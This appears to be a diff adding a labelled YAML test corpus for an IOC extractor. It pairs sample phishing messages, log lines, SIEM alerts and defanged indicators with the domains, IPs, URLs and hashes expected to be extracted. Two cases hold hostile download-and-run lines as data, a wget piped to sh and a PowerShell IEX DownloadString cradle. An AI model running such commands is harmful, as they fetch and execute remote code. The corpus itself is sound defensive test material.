@@ -1,0 +1,361 @@
+# Labeled corpus for IOC extraction (TZ §10, acceptance criterion 2: precision and recall ≥ 95%).
+#
+# Each case: `text` → expected `iocs` (to be checked) and optionally `skipped`
+# (recognized but not checked). Entries are "<type> <canonical value>" and for skipped
+# "<type> <value> <reason>". Order does not matter.
+# Values below are illustrative test data; do not treat them as real threat intel.
+
+- name: phishing-email-ru
+  text: |
+    От: Служба безопасности <noreply@sber-update[.]ru>
+    Тема: Подтвердите вход
+    Перейдите по ссылке hxxps://login.sber-update[.]ru/auth?id=4412 до конца дня.
+  iocs:
+    - domain sber-update.ru
+    - url https://login.sber-update.ru/auth?id=4412
+
+- name: proxy-log-line
+  text: >-
+    2026-10-15T12:30:45Z 10.1.2.3 TCP_MISS/200 GET http://update-check.xyz/payload.bin
+    - DIRECT/185.244.25.11 application/octet-stream
+  iocs:
+    - url http://update-check.xyz/payload.bin
+    - ipv4 185.244.25.11
+  skipped:
+    - ipv4 10.1.2.3 non_public_ip
+
+- name: sysmon-hashes-uppercase
+  text: >-
+    Image: C:\Users\ivan\AppData\Local\Temp\invoice.pdf.exe
+    Hashes: MD5=84C82835A5D21BBCF75A61706D8AB549,SHA256=ED01EBFBC9EB5BBEA545AF4D01BF5F1071661840480439C6E5BABE8E080E41AA
+  iocs:
+    - md5 84c82835a5d21bbcf75a61706d8ab549
+    - sha256 ed01ebfbc9eb5bbea545af4d01bf5f1071661840480439c6e5babe8e080e41aa
+
+- name: ssh-bruteforce
+  text: "Oct 15 03:12:01 srv sshd[2211]: Failed password for root from 218.92.0.112 port 22 ssh2"
+  iocs:
+    - ipv4 218.92.0.112
+
+- name: nginx-access-log
+  text: '91.240.118.172 - - [15/Oct/2026:10:11:12 +0300] "GET /wp-login.php HTTP/1.1" 404 153 "-" "Mozilla/5.0"'
+  iocs:
+    - ipv4 91.240.118.172
+
+- name: dns-query-log
+  text: "15-Oct-2026 10:00:01.123 client 10.0.5.20#51234: query: a1b2.c2-relay.top IN A +"
+  iocs:
+    - domain a1b2.c2-relay.top
+  skipped:
+    - ipv4 10.0.5.20 non_public_ip
+
+- name: received-header
+  text: "Received: from mail.badsender.biz (mail.badsender.biz [193.106.191.24]) by mx.victim.ru"
+  iocs:
+    - domain mail.badsender.biz
+    - ipv4 193.106.191.24
+    - domain mx.victim.ru
+
+- name: ti-report-cidr
+  text: "The actor operated from 5.188.86.0/24 and rotated C2 every 48 hours."
+  iocs:
+    - ipv4 5.188.86.0
+
+- name: reserved-example-domains
+  text: "Пример в документации: example.com и test.example.org, а также сервер app.example."
+  iocs: []
+  skipped:
+    - domain example.com non_public_domain
+    - domain test.example.org non_public_domain
+
+- name: internal-ad-domain
+  text: "Логон с dc01.corp.local на ws-114.office.lan"
+  iocs: []
+  skipped:
+    - domain dc01.corp.local non_public_domain
+    - domain ws-114.office.lan non_public_domain
+
+- name: dedupe-case-insensitive
+  text: "EVIL-CDN.com, evil-cdn.com и снова Evil-Cdn.Com"
+  iocs:
+    - domain evil-cdn.com
+
+- name: invalid-ips
+  text: "Не IP: 999.1.1.1, 010.010.010.010, 256.256.256.256"
+  iocs: []
+
+- name: json-blob
+  text: '{"domain": "cdn-telemetry.info", "ip": "94.232.41.105", "port": 443}'
+  iocs:
+    - domain cdn-telemetry.info
+    - ipv4 94.232.41.105
+
+- name: csv-export
+  text: |
+    indicator,type,first_seen
+    wallet-drainer.app,domain,2026-10-01
+    45.142.212.61,ip,2026-10-02
+    d41d8cd98f00b204e9800998ecf8427e,md5,2026-10-03
+  iocs:
+    - domain wallet-drainer.app
+    - ipv4 45.142.212.61
+    - md5 d41d8cd98f00b204e9800998ecf8427e
+
+- name: redirect-url-with-nested-url
+  text: "Клик: https://redirect.adnet-cdn.net/?u=https://evil.ru/landing"
+  iocs:
+    - url https://redirect.adnet-cdn.net/?u=https://evil.ru/landing
+
+- name: ftp-and-fxp
+  text: "Дамп выложен на ftp://files.leak-store.cc/dump.rar и зеркало fxp://mirror.leak-store.cc/dump.rar"
+  iocs:
+    - url ftp://files.leak-store.cc/dump.rar
+    - url ftp://mirror.leak-store.cc/dump.rar
+
+- name: url-with-ip-and-port
+  text: "Mozi loader: http://45.9.148.99:8080/bins/mozi.m"
+  iocs:
+    - url http://45.9.148.99:8080/bins/mozi.m
+
+- name: schemeless-www
+  text: "Пользователь заходил на www.evil-site.com/path/index.html"
+  iocs:
+    - domain www.evil-site.com
+
+- name: onion
+  text: "Панель вымогателя: http://lockbitapt6vx57t3eeqjofwgcglmutr3a35nygvokja5uuccip4ykyd.onion и зеркало darkpanel5xx.onion"
+  iocs:
+    - url http://lockbitapt6vx57t3eeqjofwgcglmutr3a35nygvokja5uuccip4ykyd.onion
+    - domain darkpanel5xx.onion
+
+- name: punycode-lookalike
+  text: "Гомоглиф: xn--80ak6aa92e.com"
+  iocs:
+    - domain xn--80ak6aa92e.com
+
+- name: su-domain
+  text: "Форум dark-market.su снова доступен"
+  iocs:
+    - domain dark-market.su
+
+- name: cyrillic-domain
+  text: "Домен: зловред.рф"
+  iocs:
+    - domain xn--b1aecgusp.xn--p1ai
+
+- name: cyrillic-url
+  text: "Фишинг: http://пример-банк.рф/login"
+  iocs:
+    - url http://xn----8sbcooqjmlkd.xn--p1ai/login
+
+- name: email-sender
+  text: "Отправитель: noreply@госуслуги-оплата.рф"
+  iocs:
+    - domain xn----8sbaja4atdwelsawfc.xn--p1ai
+
+- name: abbreviations-not-domains
+  text: "E.g. the sample (i.e. the loader) drops cfg; see sect. 4.2 a.m. p.m."
+  iocs: []
+
+- name: version-strings
+  text: "OpenSSL 1.1.1w, Windows 10.0.19045, Chrome/120.0.6099.109"
+  iocs: []
+
+- name: ip-with-port
+  text: "C2: 77.91.124.20:4444"
+  iocs:
+    - ipv4 77.91.124.20
+
+- name: public-dns
+  text: "IP-адрес 8.8.8.8 — DNS Google"
+  iocs:
+    - ipv4 8.8.8.8
+
+- name: non-public-ipv4-ranges
+  text: "127.0.0.1 169.254.10.1 100.64.1.1 192.0.2.10 0.0.0.0 255.255.255.255 172.16.5.4 224.0.0.251"
+  iocs: []
+  skipped:
+    - ipv4 127.0.0.1 non_public_ip
+    - ipv4 169.254.10.1 non_public_ip
+    - ipv4 100.64.1.1 non_public_ip
+    - ipv4 192.0.2.10 non_public_ip
+    - ipv4 0.0.0.0 non_public_ip
+    - ipv4 255.255.255.255 non_public_ip
+    - ipv4 172.16.5.4 non_public_ip
+    - ipv4 224.0.0.251 non_public_ip
+
+- name: ipv6-public
+  text: "Подключение с 2a03:2880:f12f:83:face:b00c:0:25de"
+  iocs:
+    - ipv6 2a03:2880:f12f:83:face:b00c:0:25de
+
+- name: ipv6-compressed-normalization
+  text: "Источник 2001:0db8:0000:0000:0000:ff00:0042:8329 и 2606:4700:4700:0000:0000:0000:0000:1111"
+  iocs:
+    - ipv6 2606:4700:4700::1111
+  skipped:
+    - ipv6 2001:db8::ff00:42:8329 non_public_ip
+
+- name: ipv6-link-local-with-zone
+  text: "fe80::1ff:fe23:4567:890a%eth0 neighbor"
+  iocs: []
+  skipped:
+    - ipv6 fe80::1ff:fe23:4567:890a non_public_ip
+
+- name: ipv6-in-url
+  text: "DoH: http://[2001:4860:4860::8888]/dns-query"
+  iocs:
+    - url http://[2001:4860:4860::8888]/dns-query
+
+- name: mac-and-time-not-ipv6
+  text: "MAC 00:1A:2B:3C:4D:5E at 12:30:45, std::vector<int>"
+  iocs: []
+
+- name: hash-in-url-path
+  text: "Образец: https://bazaar.abuse.ch/sample/275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f/"
+  iocs:
+    - url https://bazaar.abuse.ch/sample/275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f/
+
+- name: hash-prefixes
+  text: "sha1:3395856ce81f2b7382dee72602f798b642f14140 md5=44d88612fea8a8f36de82e1278abb02f"
+  iocs:
+    - sha1 3395856ce81f2b7382dee72602f798b642f14140
+    - md5 44d88612fea8a8f36de82e1278abb02f
+
+- name: sha512-not-split
+  text: "SHA512: cf83e1357eefb8bdf1542850d66d8007d620e4050b5715dc83f4a921d36ce9ce47d0d13c5d85f2b0ff8318d2877eec2f63b931bd47417a81a538327af927da3e"
+  iocs: []
+
+- name: guid-and-placeholder-hashes
+  text: "{3F2504E0-4F89-11D3-9A0C-0305E82C3301} 00000000000000000000000000000000 ffffffffffffffffffffffffffffffffffffffff"
+  iocs: []
+
+- name: defanged-email
+  text: "Пишите на support[at]evil-mail[.]ru"
+  iocs:
+    - domain evil-mail.ru
+
+- name: defanged-url-slash
+  text: "hxxps://evil[.]ru[/]path"
+  iocs:
+    - url https://evil.ru/path
+
+- name: defanged-dot-variants
+  text: "a-one(.)com, b-two[dot]net, c-three {.} org и d-four [.] info"
+  iocs:
+    - domain a-one.com
+    - domain b-two.net
+    - domain c-three.org
+    - domain d-four.info
+
+- name: defanged-colon
+  text: "hxxp[:]//185.215.113.66[/]bins/x86"
+  iocs:
+    - url http://185.215.113.66/bins/x86
+
+- name: url-in-angle-brackets
+  text: "Ссылка из письма: <https://docs-share.online/view?id=9>"
+  iocs:
+    - url https://docs-share.online/view?id=9
+
+- name: url-in-quotes
+  text: "wget 'http://bad-host.ru/a.sh' -O- | sh"
+  iocs:
+    - url http://bad-host.ru/a.sh
+
+- name: urls-with-trailing-punctuation
+  text: "Ссылки: http://evil1.ru/a, http://evil2.ru/b. А ещё (см. https://evil3.ru/c)."
+  iocs:
+    - url http://evil1.ru/a
+    - url http://evil2.ru/b
+    - url https://evil3.ru/c
+
+- name: url-with-balanced-parens
+  text: "https://wiki.attacker-docs.com/Page_(disambiguation) встречается в отчёте"
+  iocs:
+    - url https://wiki.attacker-docs.com/Page_(disambiguation)
+
+- name: markdown-link
+  text: "См. [отчёт](https://reports.threat-blog.io/apt-x) и таблицу"
+  iocs:
+    - url https://reports.threat-blog.io/apt-x
+
+- name: uppercase-url
+  text: "HTTP://EVIL.RU/Path?Q=1"
+  iocs:
+    - url http://evil.ru/Path?Q=1
+
+- name: url-credentials-and-fragment-dropped
+  text: "http://admin:P@ssw0rd@panel.shady-host.net:8443/login#top"
+  iocs:
+    - url http://panel.shady-host.net:8443/login
+
+- name: url-to-private-host
+  text: "Админка роутера http://192.168.1.1/admin и http://intranet/portal"
+  iocs: []
+  skipped:
+    - url http://192.168.1.1/admin non_public_ip
+    - url http://intranet/portal non_public_domain
+
+- name: file-names
+  text: "Вложения: invoice.zip, setup.py, README.md, report.pdf, document.docx, config.json"
+  iocs: []
+  skipped:
+    - domain invoice.zip file_extension_tld
+    - domain setup.py file_extension_tld
+    - domain readme.md file_extension_tld
+
+- name: powershell-cradle
+  text: "powershell -nop -c \"IEX (New-Object Net.WebClient).DownloadString('http://194.26.29.8/a.ps1')\""
+  iocs:
+    - url http://194.26.29.8/a.ps1
+
+- name: siem-alert-ru
+  text: |
+    [Критично] Обнаружено обращение к C2.
+    Хост: buh-pc-07 (10.20.30.40)
+    Назначение: 194.169.175.233:8443 (srv-telemetry.click)
+    Процесс: rundll32.exe, SHA1 71b107934e356fb1f1006c16c2abbcf6fd8d52c4
+  iocs:
+    - ipv4 194.169.175.233
+    - domain srv-telemetry.click
+    - sha1 71b107934e356fb1f1006c16c2abbcf6fd8d52c4
+  skipped:
+    - ipv4 10.20.30.40 non_public_ip
+
+- name: markdown-table
+  text: |
+    | IOC | Тип |
+    |---|---|
+    | c284a449f2a6febe061ec6388a3f855c | MD5 |
+    | d8b53fa0340e2d7ce62c220aa40912a13d2d2e08d9c7e6e63683b0213e841f9b | SHA256 |
+    | malware-drop.top | домен |
+  iocs:
+    - md5 c284a449f2a6febe061ec6388a3f855c
+    - sha256 d8b53fa0340e2d7ce62c220aa40912a13d2d2e08d9c7e6e63683b0213e841f9b
+    - domain malware-drop.top
+
+- name: telegram-message
+  text: "🚨 Новая волна! Домены: pochta-rf.online, mos-ru.site 🔥 IP: 141.98.10.5"
+  iocs:
+    - domain pochta-rf.online
+    - domain mos-ru.site
+    - ipv4 141.98.10.5
+
+- name: base64-noise
+  text: "aGVsbG8gd29ybGQ= ZXZpbC5ydQ== TVqQAAMAAAAEAAAA//8AALgAAAAAAAAAQAAAAAAAAAAA"
+  iocs: []
+
+- name: whitespace-only
+  text: "   \n\t  "
+  iocs: []
+
+- name: single-hash
+  text: "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855"
+  iocs:
+    - sha256 e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855
+
+- name: single-domain-trailing-dot
+  text: "evil-dns.ru."
+  iocs:
+    - domain evil-dns.ru
